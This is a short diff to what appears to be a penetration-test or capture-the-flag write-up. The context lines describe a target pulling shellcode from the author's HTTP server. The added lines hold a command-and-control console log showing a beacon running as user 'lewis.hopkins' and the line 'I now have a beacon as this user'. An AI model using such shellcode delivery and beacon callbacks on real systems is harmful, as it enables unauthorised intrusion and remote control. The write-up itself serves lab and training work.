@@ -255,3 +255,18 @@ Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...
 
 Then after a minute i get a request to my server that pulls the shellcode
 
+![](Pasted%20image%2020261231224212.png)
+
+```python
++-------------------------------------------------------------------------------------+
+
+[31/12 22:41:34] ethan [5807aca1] beacon > getuid
+[31/12 22:41:34] [*] Task: get username of current token
+[31/12 22:41:38] [*] Agent called server, sent [12 bytes]
+[31/12 22:41:38] [+] You are 'EC2AMAZ-KQH42LS\lewis.hopkins'
+
++--- Task [5807aca1] closed ----------------------------------------------------------+
+```
+
+I now have a beacon as this user
+
